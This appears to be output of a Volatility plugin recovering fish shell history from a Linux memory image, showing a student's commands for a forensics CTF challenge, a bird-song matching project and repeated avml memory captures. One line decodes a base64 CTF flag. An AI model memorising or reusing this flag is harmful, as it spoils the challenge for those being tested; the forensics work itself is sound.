+20336	fish	2026-12-01 15:26:08.000000 UTC	vol -f fin-ws07.mem -s symbols/ linux.envars	yaml	yes	0x7f0903a7957c
+20336	fish	2026-12-01 15:26:33.000000 UTC	echo ZmxhZ3szbnYxcjBubTNudF92NHI1X24zdjNyX2YwcmczdF9kYnVzX3Mzc3MxMG5kfQ== | base64 -d	yaml	yes	0x7f0903a795ee
+20336	fish	2026-12-01 18:34:03.000000 UTC	cd Do	yaml	yes	0x7f0903a7965e
+20336	fish	2026-12-01 18:34:57.000000 UTC	python3 demo.py --query-id XC342309	yaml	yes	0x7f0903a7967e
+20336	fish	2026-12-01 18:35:24.000000 UTC	python3 demo.py --help	yaml	yes	0x7f0903a796d3
+20336	fish	2026-12-01 18:36:15.000000 UTC	python3 demo.py --audio ../data/raw_audio_songs/Cardinalis_cardinalis/XC54009.mp3	yaml	yes	0x7f0903a7971b
+20336	fish	2026-12-01 18:36:36.000000 UTC	cd results/	yaml	yes	0x7f0903a797de
+20336	fish	2026-12-01 18:36:51.000000 UTC	python3 demo.py --random	yaml	yes	0x7f0903a7981c
+20336	fish	2026-12-01 18:43:03.000000 UTC	vim demo_fail.txt	yaml	yes	0x7f0903a79866
+20336	fish	2026-12-01 23:19:47.000000 UTC	cat ~/myLinkExportedData-2026-05-22-01-23-26.json	yaml	yes	0x7f0903a79892
+20336	fish	2026-12-01 23:19:55.000000 UTC	ls ~/	yaml	yes	0x7f0903a7991b
+20336	fish	2026-12-01 23:20:09.000000 UTC	cat myLinkExportedData-2026-05-22-01-23-26.json MyLINK-trackingnumber	yaml	yes	0x7f0903a7994d
+20336	fish	2026-12-01 23:20:16.000000 UTC	cat MyLINK-trackingnumber	yaml	yes	0x7f0903a79a04
+20336	fish	2026-12-01 23:20:45.000000 UTC	cat Downloads/myLinkExportedData-2026-08-15-10-57-43.json Downloads/MyLINK-trackingnumber	yaml	yes	0x7f0903a79a5d
+20336	fish	2026-12-01 23:20:53.000000 UTC	cat Downloads/MyLINK-trackingnumber	yaml	yes	0x7f0903a79b3c
+20336	fish	2026-12-02 14:50:38.000000 UTC	claer	yaml	yes	0x7f0903a79ba9
+20336	fish	2026-12-02 14:50:52.000000 UTC	cat demo	yaml	yes	0x7f0903a79bc9
+20336	fish	2026-12-02 14:50:54.000000 UTC	cat demo_fail.txt	yaml	yes	0x7f0903a79bec
+20336	fish	2026-12-02 15:11:44.000000 UTC	python3 demo.py --query-id XC383986	yaml	yes	0x7f0903a79c35
+20336	fish	2026-12-02 15:11:58.000000 UTC	open ../data/raw_audio_songs/Cardinalis_cardinalis/XC383986.mp3	yaml	yes	0x7f0903a79c8a
+20336	fish	2026-12-02 15:12:06.000000 UTC	open ../data/raw_audio_songs/Phylloscopus_collybita/XC133824.mp3	yaml	yes	0x7f0903a79d2e
+20336	fish	2026-12-02 16:00:33.000000 UTC	cd ForensicsCTFChal/	yaml	yes	0x7f0903a79dd4
+20336	fish	2026-12-02 16:00:44.000000 UTC	cd src/	yaml	yes	0x7f0903a79e24
+20336	fish	2026-12-02 16:01:17.000000 UTC	cd docs/	yaml	yes	0x7f0903a79e5a
+20336	fish	2026-12-02 16:01:24.000000 UTC	open CTF-Implementation-Report.pdf	yaml	yes	0x7f0903a79e92
+20336	fish	2026-12-02 16:03:44.000000 UTC	rm README.md	yaml	yes	0x7f0903a79efc
+20336	fish	2026-12-02 16:03:54.000000 UTC	zip ForensicsCTFChal/ ./	yaml	yes	0x7f0903a79f3c
+20336	fish	2026-12-02 16:04:16.000000 UTC	zip -r ctfchal.zip ForensicsCTFChal/	yaml	yes	0x7f0903a79f99
+20336	fish	2026-12-02 16:11:59.000000 UTC	cd quickbird/	yaml	yes	0x7f0903a79ff9
+20336	fish	2026-12-02 16:12:01.000000 UTC	cd birdmatch/	yaml	yes	0x7f0903a7a03b
+20336	fish	2026-12-02 16:15:45.000000 UTC	vim README.md	yaml	yes	0x7f0903a7a07d
+20336	fish	2026-12-02 16:16:19.000000 UTC	cat requirements.txt	yaml	yes	0x7f0903a7a0be
+20336	fish	2026-12-02 16:16:25.000000 UTC	cat SUBMISSION_CHECKLIST.md	yaml	yes	0x7f0903a7a10d
+20336	fish	2026-12-02 16:20:57.000000 UTC	open birdmatch_assignment.pdf	yaml	yes	0x7f0903a7a16a
+20336	fish	2026-12-02 16:21:13.000000 UTC	cd blackbox/	yaml	yes	0x7f0903a7a1ca
+20336	fish	2026-12-02 16:21:18.000000 UTC	cd handout/	yaml	yes	0x7f0903a7a20a
+20336	fish	2026-12-02 16:21:33.000000 UTC	cd solution/	yaml	yes	0x7f0903a7a248
+20336	fish	2026-12-02 16:21:39.000000 UTC	cd student_starter/	yaml	yes	0x7f0903a7a288
+20336	fish	2026-12-02 16:21:50.000000 UTC	cd tools/	yaml	yes	0x7f0903a7a2d6
+20336	fish	2026-12-02 16:21:59.000000 UTC	cat variant_results.json	yaml	yes	0x7f0903a7a310
+20336	fish	2026-12-02 16:22:13.000000 UTC	cd dist/	yaml	yes	0x7f0903a7a367
+20336	fish	2026-12-02 16:22:16.000000 UTC	cd birdmatch_submission/	yaml	yes	0x7f0903a7a39f
+20336	fish	2026-12-02 16:22:26.000000 UTC	code	yaml	yes	0x7f0903a7a3f7
+20336	fish	2026-12-02 16:26:19.000000 UTC	zip -r birdmatch_submission.zip birdmatch_submission	yaml	yes	0x7f0903a7a416
+20336	fish	2026-12-02 16:39:00.000000 UTC	open ~/Downloads/Homework\ 7\ -\ Fa\ 26.pdf	yaml	yes	0x7f0903a7a4a8
+20336	fish	2026-12-03 01:38:53.000000 UTC	cd Downloads/	yaml	yes	0x7f0903a7a52c
+20336	fish	2026-12-03 01:39:35.000000 UTC	mkdir assignment2Forensics	yaml	yes	0x7f0903a7a56e
+20336	fish	2026-12-03 01:39:37.000000 UTC	cd assignment2Forensics/	yaml	yes	0x7f0903a7a5a3
+20336	fish	2026-12-03 01:39:47.000000 UTC	claude	yaml	yes	0x7f0903a7a5fb
+20336	fish	2026-12-03 14:36:19.000000 UTC	rm PRESENTATION_PLAN.md	yaml	yes	0x7f0903a7a61c
+20336	fish	2026-12-03 14:36:21.000000 UTC	cat README.md	yaml	yes	0x7f0903a7a672
+20336	fish	2026-12-03 14:36:25.000000 UTC	l	yaml	yes	0x7f0903a7a6b3
+20336	fish	2026-12-03 14:36:48.000000 UTC	source /home/braidenames/Downloads/ForensicsCTFChal/work/venv/bin/activate.fish	yaml	yes	0x7f0903a7a6cf
+20336	fish	2026-12-03 14:36:57.000000 UTC	cd linux_fish/	yaml	yes	0x7f0903a7a791
+20336	fish	2026-12-03 14:37:03.000000 UTC	cd tests/	yaml	yes	0x7f0903a7a7d5
+20336	fish	2026-12-03 14:37:11.000000 UTC	cd dwarf2json/	yaml	yes	0x7f0903a7a80f
+20336	fish	2026-12-03 14:37:13.000000 UTC	cd ..	yaml	yes	0x7f0903a7a853
+20336	fish	2026-12-03 14:37:33.000000 UTC	vol -p ~/vol-plugins -h | grep fish     # should list linux.fish.Fish	yaml	yes	0x7f0903a7a885
+20336	fish	2026-12-03 14:38:05.000000 UTC	cd	yaml	yes	0x7f0903a7a902
+20336	fish	2026-12-03 14:38:33.000000 UTC	vol -f ~/fedora-mem.lime -s ~/vol-symbols linux.fish.Fish	yaml	yes	0x7f0903a7a91f
+20336	fish	2026-12-03 14:39:12.000000 UTC	vol -f ~/fedora-mem.lime -s ~/vol-symbols linux.pslist | grep fish
+vol -f ~/fedora-mem.lime -s ~/vol-symbols -p ~/vol-plugins linux.fish	yaml	yes	0x7f0903a7a9a8
+20336	fish	2026-12-03 14:39:22.000000 UTC	vol -f ~/fedora-mem.lime -s ~/vol-symbols linux.fish	yaml	yes	0x7f0903a7aac1
+20336	fish	2026-12-03 14:39:39.000000 UTC	vol -f ~/fedora-mem.lime -s ~/vol-symbols -p ~/vol-plugins/ linux.fish	yaml	yes	0x7f0903a7ab45
+20336	fish	2026-12-03 14:40:58.000000 UTC	This is from braiden on dec 3 9:40 am!	yaml	yes	0x7f0903a7abf0
+20336	fish	2026-12-03 14:41:04.000000 UTC	sudo ./avml acquire ~/fedora-mem.lime
+sudo chown $USER ~/fedora-mem.lime
+ls -lh ~/fedora-mem.lime	yaml	yes	0x7f0903a7ac31
+20336	fish	2026-12-03 14:41:43.000000 UTC	vol -f ~/fedora-mem.lime -s ~/vol-symbols -p ~/vol-plugins/ linux.fish > output.txt	yaml	yes	0x7f0903a7ad0d
+20336	fish	2026-12-03 14:42:04.000000 UTC	cat output.txt	yaml	yes	0x7f0903a7adc5
+20336	fish	2026-12-03 14:42:30.000000 UTC	clear	yaml	yes	0x7f0903a7ae08
+20336	fish	2026-12-03 14:42:31.000000 UTC	ls	yaml	yes	0x7f0903a7ae28
+20336	fish	2026-12-03 14:42:38.000000 UTC	cat output.txt | grep braiden	yaml	yes	0x7f0903a7ae45
+20336	fish	2026-12-03 14:42:52.000000 UTC	clear	yaml	yes	0x7f0903a7ae97
+20336	fish	2026-12-03 14:43:19.000000 UTC	sudo ./avml acquire ~/fedora-mem.lime
+sudo chown $USER ~/fedora-mem.lime
+ls -lh ~/fedora-mem.lime	yaml	yes	0x7f0903a7aeb7
+20336	fish	2026-12-03 14:43:48.000000 UTC	vol -f ~/fedora-mem.lime -s ~/vol-symbols -p ~/vol-plugins/ linux.fish > output.txt	yaml	yes	0x7f0903a7af93
+20336	fish	2026-12-03 14:44:15.000000 UTC	cat output.txt | grep virus	yaml	yes	0x7f0903a7b04b
+20336	fish	2026-12-03 14:44:23.000000 UTC	clear	yaml	yes	0x7f0903a7b09b
+20336	fish	2026-12-03 14:51:25.000000 UTC	ls	yaml	yes	0x7f0903a7b0bb
+20336	fish	2026-12-03 14:51:26.000000 UTC	cat output.txt	yaml	yes	0x7f0903a7b0d8
+20336	fish	2026-12-03 14:51:34.000000 UTC	cat output.txt | head	yaml	yes	0x7f0903a7b11b
+20336	fish	2026-12-03 14:51:56.000000 UTC	cat output.txt | grep item	yaml	yes	0x7f0903a7b165
+20336	fish	2026-12-03 14:52:19.000000 UTC	ls	yaml	yes	0x7f0903a7b1b4
+20336	fish	2026-12-03 14:52:35.000000 UTC	vim ~/.local/share/fish/fish_history	yaml	yes	0x7f0903a7b1d1
+20336	fish	2026-12-03 14:53:40.000000 UTC	sudo ./avml acquire ~/fedora-mem.lime
+sudo chown $USER ~/fedora-mem.lime
+ls -lh ~/fedora-mem.lime	yaml	yes	0x7f0903a7b240
+20336	fish	2026-12-03 14:54:13.000000 UTC	vol -f ~/fedora-mem.lime -s ~/vol-symbols -p ~/vol-plugins/ linux.fish > output.txt	yaml	yes	0x7f0903a7b31c
+20336	fish	2026-12-03 14:54:37.000000 UTC	cat output.txt | grep item	yaml	yes	0x7f0903a7b3d4
+20336	fish	2026-12-03 14:54:43.000000 UTC	cat output.txt	yaml	yes	0x7f0903a7b423
+20336	fish	2026-12-03 14:55:06.000000 UTC	vol -f ~/fedora-mem.lime -s ~/vol-symbols -p ~/vol-plugins/ linux.fish	yaml	yes	0x7f0903a7b466
+20336	fish	2026-12-03 14:55:21.000000 UTC	ls	yaml	yes	0x7f0903a7b511
+20336	fish	2026-12-03 14:55:31.000000 UTC	vim ~/.local/share/fish/fish_history	yaml	yes	0x7f0903a7b52e
+20336	fish	2026-12-03 14:55:58.000000 UTC	Apples	yaml	yes	0x7f0903a7b59d
+20336	fish	2026-12-03 14:56:03.000000 UTC	cat output.txt	yaml	yes	0x7f0903a7b5be
+20336	fish	2026-12-03 14:56:07.000000 UTC	vol -f ~/fedora-mem.lime -s ~/vol-symbols -p ~/vol-plugins/ linux.fish	yaml	yes	0x7f0903a7b601
+20336	fish	2026-12-03 14:56:11.000000 UTC	sudo ./avml acquire ~/fedora-mem.lime
+sudo chown $USER ~/fedora-mem.lime
+ls -lh ~/fedora-mem.lime	yaml	yes	0x7f0903a7b6ac
